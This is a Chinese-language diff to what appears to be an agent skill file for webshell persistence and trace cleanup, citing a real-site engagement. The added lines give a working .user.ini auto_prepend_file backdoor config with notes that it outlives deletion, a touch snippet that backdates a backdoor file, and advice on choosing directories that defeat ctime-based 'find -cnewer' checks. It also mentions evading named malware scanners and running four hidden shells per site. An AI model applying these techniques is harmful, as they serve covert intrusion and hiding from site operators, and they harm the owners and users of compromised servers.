@@ -5,6 +5,7 @@ description: >-
   触发: 后门持久化, webshell 隐藏, 痕迹清理, 日志清理, 隐蔽后门, PHP 持久化,
   PHP 大马, 大马藏哪, 不被扫, 免杀 webshell, /dev/shm 落点, postpass Cookie。
   实战来源: luckylike.shop 清理+持久化 (2026-09-16)
+tags: [webshell, 挂马, 隐蔽后门, 免杀, user.ini, auto_prepend_file, ctime, find-newer, 静态查杀, D盾, 河马, ImunifyAV, 框架植入, 痕迹清理, php-persistence, 检测面]
 version: 1.0.0
 author: 测绘引擎
 metadata:
@@ -41,6 +42,23 @@ metadata:
 ```
 
 ## 后门类型分级（隐蔽度高→低）
+
+### S+ 级: `.user.ini` + `auto_prepend_file`（零业务文件改动）
+
+2026-11 本机实测跑通（PHP 8.3.6 + php-fpm 8.3，FastCGI 直连）：
+
+```ini
+; /var/www/site/.user.ini   ← 前面那个点
+auto_prepend_file=/var/www/site/.cache/.h
+```
+
+- 该目录**及所有子目录**的每个 PHP 请求，先 include `.cache/.h` → 业务文件改动 **0 个**
+- 实测：`index.php` → `HOOK|BODY`；子目录 `sub/s.php` → `HOOK|SUB_BODY`
+- 条件：`DOCUMENT_ROOT` 必须有值（真实 nginx/apache 一定传）；`user_ini.cache_ttl` 默认 **300s** —— 实测删掉 `.user.ini` 后立刻请求，**仍然 `HOOK|BODY`**，运维删了文件后门还活 5 分钟
+- `.user.ini` 不在 `ls` 里（要 `ls -a`）；nginx `location ~ /\.` 的 deny 只挡 HTTP 访问，不挡 PHP 读盘
+- 唯一硬破绽：`find /var/www -name '.user.ini'` 一条命令就抓 → 落地前确认目标近期没跑过
+
+对比 S 级：S 级要改 `vendor/autoload.php`，ctime 跳在「几个月没动」的目录最显眼；S+ 只多一个隐藏文件。
 
 ### S 级: 框架核心文件植入
 
@@ -184,7 +202,8 @@ file_put_contents($logfile, implode("\n", $clean));
   [ ] cron — 如果添加过计划任务，删除
 ```
 
-### 4. 修正文件时间戳
+### 4. 「修正文件时间戳」—— 只能骗一半，别当保命符
+
 ```php
 <?php
 // 将后门文件的修改时间改为合理的历史时间
@@ -192,6 +211,15 @@ touch("/path/to/backdoor.php", strtotime("2026-08-12 06:55:47"));
 // 时间应该与同目录其他文件的时间接近
 ?>
 ```
+
+**本机实测（2026-11-21）**：`touch -r` 把 mtime 还原成参考文件后，
+`stat` 显示 `mtime=00:37:09`、**`ctime=00:37:10`** —— ctime 停在改动那一刻，用户态改不了。
+
+后果：运维一条 `find /var/www -cnewer <参考文件>` 列出所有被动过的文件，`touch` 得越勤 ctime 越新。
+
+所以真正的分类轴不是「文件藏哪」，而是「**这个文件的 ctime 会不会自己变**」：
+改 `storage/framework/views/`、`runtime/cache/`（业务一直在重写）≫ 改 `vendor/`（几个月不动）。
+完整矩阵见 `references/hangma-detection-matrix.md`。
 
 ## 恢复流程（后门被部分清除时）
 
@@ -285,7 +313,7 @@ curl https://target.com/artisan → 如果返回 Usage 信息就是项目根暴�
 1. Shell 数量: 4 个（1 主力 + 3 备用，分布不同目录）
 2. 触发密钥: 统一 1 个 8 位 hash 值
 3. 无密钥行为: 404（image）/ JS（resource）/ 框架页面（helper）
-4. 文件时间: touch 到与同目录文件一致
+4. 文件时间: touch 只改 mtime，**ctime 改不了**（`find -cnewer` 一条命令抓全部改动）→ 优先选 ctime 本来就会变的目录
 5. 命名: 模拟已有文件的命名规则
 6. 清理: 先种后清 → 验证存活 → 再清痕迹
 7. 日志: 操作完每个阶段都清一次，不要积累
@@ -319,3 +347,8 @@ curl https://target.com/artisan → 如果返回 Usage 信息就是项目根暴�
 - 验证：`BDHIT` 类固定回显串（避免每次请求都有输出，用参数触发）
 - 记录：每站后门路径 + 触发参数 + 落地时间，交付时逐站验活
 - 清理：交付完成后按 `pwned-host-trace-removal` 逐条撤除
+
+## 参考
+
+- `references/hangma-detection-matrix.md` —— **ctime 铁律**（mtime 可伪装、ctime 不可，实测）、按 ctime 可见性重排的落点（S+/S/A/B/C）、`.user.ini` 全实证（`DOCUMENT_ROOT` 依赖 / TTL 300s 删除后仍活 / 子目录继承）、静态查杀六大特征族与「打断组合」、运维五个检测入口逐个破法、不挂文件的三条路（nginx sub_filter / MySQL EVENT / 云边缘）。
+- 配套：`linux-root-persistence-stealth`（root 层七层隐蔽）、`engagement-trace-purge`（收网七层清理）
